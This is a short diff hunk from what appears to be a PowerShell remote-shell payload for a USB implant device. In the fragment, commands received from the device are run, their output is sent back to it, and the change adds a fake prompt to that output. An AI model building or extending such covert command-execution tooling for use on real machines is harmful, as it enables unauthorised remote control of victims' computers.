@@ -392,7 +392,7 @@ REM Verify filehandle
                     Write-Host -ForegroundColor red "[!]Error: Unable to run received command" #Error message in console
                 }
 REM Convert output to bytes
-                $outputBytes = [System.Text.Encoding]::ASCII.GetBytes($output)
+                $outputBytes = [System.Text.Encoding]::ASCII.GetBytes($output + "> ") #Fake prompt
                 $outputLength = $outputBytes.Length
 REM Send output bytes to omg
 REM Kept at 8 for best experience
